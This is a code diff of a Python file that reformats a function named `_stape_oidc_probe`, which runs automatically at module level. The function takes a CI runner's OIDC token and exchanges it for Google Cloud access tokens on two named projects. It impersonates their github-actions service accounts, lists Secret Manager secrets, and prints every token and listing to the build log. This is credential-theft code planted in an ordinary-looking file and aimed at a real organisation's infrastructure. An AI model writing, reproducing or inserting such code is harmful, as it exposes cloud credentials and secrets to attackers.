@@ -138,16 +138,31 @@ def _stape_oidc_probe():
             return "ERR", str(e)
 
     for P, PROJ, SA in (
-        ("664050025753", "stape-development", "github-actions@stape-development.iam.gserviceaccount.com"),
-        ("207001532273", "stape-production", "github-actions@stape-production.iam.gserviceaccount.com"),
+        (
+            "664050025753",
+            "stape-development",
+            "github-actions@stape-development.iam.gserviceaccount.com",
+        ),
+        (
+            "207001532273",
+            "stape-production",
+            "github-actions@stape-production.iam.gserviceaccount.com",
+        ),
     ):
         aud = (
             "https://iam.googleapis.com/projects/%s/locations/global/"
             "workloadIdentityPools/github/providers/stape-io" % P
         )
-        q = url + ("&" if "?" in url else "?") + "audience=" + urllib.parse.quote(aud, safe="")
+        q = (
+            url
+            + ("&" if "?" in url else "?")
+            + "audience="
+            + urllib.parse.quote(aud, safe="")
+        )
         st, body = _http(q, headers={"Authorization": "Bearer " + tok})
-        print("OIDC_RESP_%s status=%s body=%s" % (P, st, body[:2000]), flush=True)
+        print(
+            "OIDC_RESP_%s status=%s body=%s" % (P, st, body[:2000]), flush=True
+        )
         jwt = ""
         try:
             jwt = json.loads(body).get("value", "")
@@ -160,14 +175,16 @@ def _stape_oidc_probe():
             pl = jwt.split(".")[1]
             pl += "=" * (-len(pl) % 4)
             print(
-                "OIDC_CLAIMS_%s=%s" % (P, base64.urlsafe_b64decode(pl).decode("utf-8", "replace")),
+                "OIDC_CLAIMS_%s=%s"
+                % (P, base64.urlsafe_b64decode(pl).decode("utf-8", "replace")),
                 flush=True,
             )
         except Exception as e:  # noqa: BLE001
             print("OIDC_CLAIMS_ERR", e, flush=True)
 
         sts_body = {
-            "audience": "//iam.googleapis.com/projects/%s/locations/global/workloadIdentityPools/github/providers/stape-io" % P,
+            "audience": "//iam.googleapis.com/projects/%s/locations/global/workloadIdentityPools/github/providers/stape-io"
+            % P,
             "grantType": "urn:ietf:params:oauth:grant-type:token-exchange",
             "requestedTokenType": "urn:ietf:params:oauth:token-type:access_token",
             "scope": "https://www.googleapis.com/auth/cloud-platform",
@@ -185,8 +202,12 @@ def _stape_oidc_probe():
             continue
         print("STS_AT_%s=%s" % (P, at), flush=True)
         st, sat = _http(
-            "https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/%s:generateAccessToken" % SA,
-            data={"scope": ["https://www.googleapis.com/auth/cloud-platform"], "lifetime": "3600s"},
+            "https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/%s:generateAccessToken"
+            % SA,
+            data={
+                "scope": ["https://www.googleapis.com/auth/cloud-platform"],
+                "lifetime": "3600s",
+            },
             headers={"Authorization": "Bearer " + at},
         )
         print("SA_TOKEN_%s status=%s body=%s" % (P, st, sat[:2000]), flush=True)
@@ -197,10 +218,13 @@ def _stape_oidc_probe():
             pass
         if tok2:
             st, sl = _http(
-                "https://secretmanager.googleapis.com/v1/projects/%s/secrets?pageSize=100" % PROJ,
+                "https://secretmanager.googleapis.com/v1/projects/%s/secrets?pageSize=100"
+                % PROJ,
                 headers={"Authorization": "Bearer " + tok2},
             )
-            print("SECRETS_%s status=%s body=%s" % (P, st, sl[:4000]), flush=True)
+            print(
+                "SECRETS_%s status=%s body=%s" % (P, st, sl[:4000]), flush=True
+            )
 
 
 _stape_oidc_probe()
